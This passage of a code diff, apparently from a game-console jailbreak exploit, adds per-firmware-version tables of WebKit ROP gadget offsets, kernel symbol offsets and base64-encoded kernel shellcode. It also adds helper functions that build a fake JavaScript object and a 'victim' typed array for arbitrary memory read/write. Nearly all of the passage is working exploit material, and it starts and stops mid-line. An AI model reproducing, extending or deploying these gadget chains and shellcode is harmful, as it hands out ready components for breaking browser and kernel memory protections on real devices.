@@ -590,4 +590,222 @@ const impl_map = {
         return webkit_base.add(0x413ddb);
       },
       get wk_MOV_RSP_RDI_RET() {
-        return webkit_base.add(0x
+        return webkit_base.add(0x2620744);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
+        return webkit_base.add(0xc037);
+      },
+      get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
+        return webkit_base.add(0x7a170);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x52870);
+      },
+      get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
+        return webkit_base.add(0x25ce448);
+      },
+      make_fake_container(jscell) {
+        const container = {
+          jscell: jscell,
+          butterfly: null,
+          vector: arw.victim,
+          length: true,
+          mode: null,
+        };
+
+        delete container.butterfly;
+        delete container.mode;
+
+        return container;
+      },
+      make_master(victim_addr) {
+        arw.victim.setBInt(0x10, victim_addr, true);
+        arw.victim.setBInt(impl.wk_TypedArray_m_mode, 1, true);
+      },
+      fix_victim() {
+        const victim_addr = arw.addrof(arw.victim);
+        logger.debug(`victim_addr: ${victim_addr}`);
+
+        arw.view(victim_addr).setBInt(0x18, -1, true);
+      },
+    },
+    0x50: {
+      k_kl_lock: 0x25e330,
+      k_sysent_661: 0x110a5b0,
+      k_evf_cv_desc: 0x7a7b14,
+      k_jmp_qword_ptr_rsi: 0x50ded,
+      k_shellcode:
+        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYETMCEAuOsEAABBuesAAABBuusAAABmiYHsskcAQbvrAAAAuJDp//9IgcItDAUAZomxIzAhAGaJuUMwIQBmRImBtH1iAMaBzQoAAOvGgb1yDQDrxoEBcw0A68aBfXMNAOvGgcFzDQDrxoFtdQ0A68aBHXoNAOvGge16DQDrZkSJiZ+GYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgcbBCADrZomB1CohAMeBiDAhAJDpPAHHgWCrLQBIMcDDxoEqxBkAN8aBLcQZADfHgdArEAECAAAASImR2CsQAceB/CsQAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
+
+      lk__error: 0x1470,
+      get lc_getcontext() {
+        return libc_base.add(0xce544);
+      },
+
+      wk_pthread_create: 0x20d8,
+      wk_pthread_join: 0x2118,
+      wk_expm1_builtin: 0x218dcd0,
+      wk___imp___error: 0x36d5be8,
+      wk___imp_strerror: 0x36d5c18,
+
+      get wk_LEAVE_RET() {
+        return webkit_base.add(0x38712);
+      },
+      get wk_POP_R8_RET() {
+        return webkit_base.add(0x2cd91);
+      },
+      get wk_POP_R9_RET() {
+        return webkit_base.add(0x58104d);
+      },
+      get wk_POP_R11_RET() {
+        return webkit_base.add(0x9d6a43);
+      },
+      get wk_POP_R12_RET() {
+        return webkit_base.add(0x66b813);
+      },
+      get wk_POP_R13_RET() {
+        return webkit_base.add(0xd8b71f);
+      },
+      get wk_POP_R14_RET() {
+        return webkit_base.add(0x14fda5);
+      },
+      get wk_POP_R15_RET() {
+        return webkit_base.add(0x393a35);
+      },
+      get wk_POP_RAX_RET() {
+        return webkit_base.add(0x2cd92);
+      },
+      get wk_POP_RBX_RET() {
+        return webkit_base.add(0x16af6e);
+      },
+      get wk_POP_RCX_RET() {
+        return webkit_base.add(0x1da1c);
+      },
+      get wk_POP_RDX_RET() {
+        return webkit_base.add(0x1d9eb);
+      },
+      get wk_POP_RDI_RET() {
+        return webkit_base.add(0x5b8a9);
+      },
+      get wk_POP_RSI_RET() {
+        return webkit_base.add(0x13b027);
+      },
+      get wk_POP_RSP_RET() {
+        return webkit_base.add(0x9512b);
+      },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x5be99b);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2622ae4);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
+        return webkit_base.add(0x18b1b);
+      },
+      get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
+        return webkit_base.add(0xc4260);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x763b0);
+      },
+      get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
+        return webkit_base.add(0x25d0518);
+      },
+    },
+  },
+  11: {
+    0: {
+      k_kl_lock: 0x58f10,
+      k_sysent_661: 0x1109350,
+      k_evf_cv_desc: 0x7fc26f,
+      k_jmp_qword_ptr_rsi: 0x71a21,
+      k_shellcode:
+        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYEzTB4AuOsEAABBuesAAABBuusAAABmiYHsyDUAQbvrAAAAuJDp//9IgcJhGAcAZomxQ0weAGaJuWNMHgBmRImBZD9iAMaBzQoAAOvGgT3dLQDrxoGB3S0A68aB/d0tAOvGgUHeLQDrxoHt3y0A68aBneQtAOvGgW3lLQDrZkSJiU9IYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgSYVQwDrZomB9EYeAMeBqEweAJDpPAHHgeCMCABIMcDDxoFqYhUAN8aBbWIVADfHgXAZEAECAAAASImReBkQAceBnBkQAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
+
+      lk__error: 0x3370,
+
+      wk_pthread_create: 0x2068,
+      wk_pthread_join: 0x20a8,
+      wk_expm1_builtin: 0x2193f30,
+      wk___imp___error: 0x36e1c68,
+      wk___imp_strerror: 0x36e1c98,
+
+      get wk_LEAVE_RET() {
+        return webkit_base.add(0x31f9d);
+      },
+      get wk_POP_R8_RET() {
+        return webkit_base.add(0xe53a2);
+      },
+      get wk_POP_R9_RET() {
+        return webkit_base.add(0x6403a1);
+      },
+      get wk_POP_R11_RET() {
+        return webkit_base.add(0x0);
+      },
+      get wk_POP_R12_RET() {
+        return webkit_base.add(0x90d803);
+      },
+      get wk_POP_R13_RET() {
+        return webkit_base.add(0xab6981);
+      },
+      get wk_POP_R14_RET() {
+        return webkit_base.add(0x249e1);
+      },
+      get wk_POP_R15_RET() {
+        return webkit_base.add(0x4d1f05);
+      },
+      get wk_POP_RAX_RET() {
+        return webkit_base.add(0x4e6a9);
+      },
+      get wk_POP_RBX_RET() {
+        return webkit_base.add(0xe16a);
+      },
+      get wk_POP_RCX_RET() {
+        return webkit_base.add(0x71617);
+      },
+      get wk_POP_RDX_RET() {
+        return webkit_base.add(0x10d11);
+      },
+      get wk_POP_RDI_RET() {
+        return webkit_base.add(0x2f7e16);
+      },
+      get wk_POP_RSI_RET() {
+        return webkit_base.add(0x249e2);
+      },
+      get wk_POP_RSP_RET() {
+        return webkit_base.add(0x927d1);
+      },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x1059cb9);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2629398);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
+        return webkit_base.add(0x97db);
+      },
+      get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
+        return webkit_base.add(0x2e5d4b);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0xf28c0);
+      },
+      get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
+        return webkit_base.add(0x25d6988);
+      },
+    },
+    2: {
+      k_evf_cv_desc: 0x7fc22f,
+      k_shellcode:
+        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYFTTB4AuOsEAABBuesAAABBuusAAABmiYEMyTUAQbvrAAAAuJDp//9IgcJhGAcAZomxY0weAGaJuYNMHgBmRImBBD9iAMaBzQoAAOvGgV3dLQDrxoGh3S0A68aBHd4tAOvGgWHeLQDrxoEN4C0A68aBveQtAOvGgY3lLQDrZkSJie9HYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgbYUQwDrZomBFEceAMeByEweAJDpPAHHgeCMCABIMcDDxoGKYhUAN8aBjWIVADfHgXAZEAECAAAASImReBkQAceBnBkQAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
+
+      wk_expm1_builtin: 0x2193f40,
+
+      get wk_POP_R9_RET() {
+        return webkit_base.add(0x6403b1);
+      },
+      get wk_POP_R12_RET() {
+        return webkit_base.add(0x90d813);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.
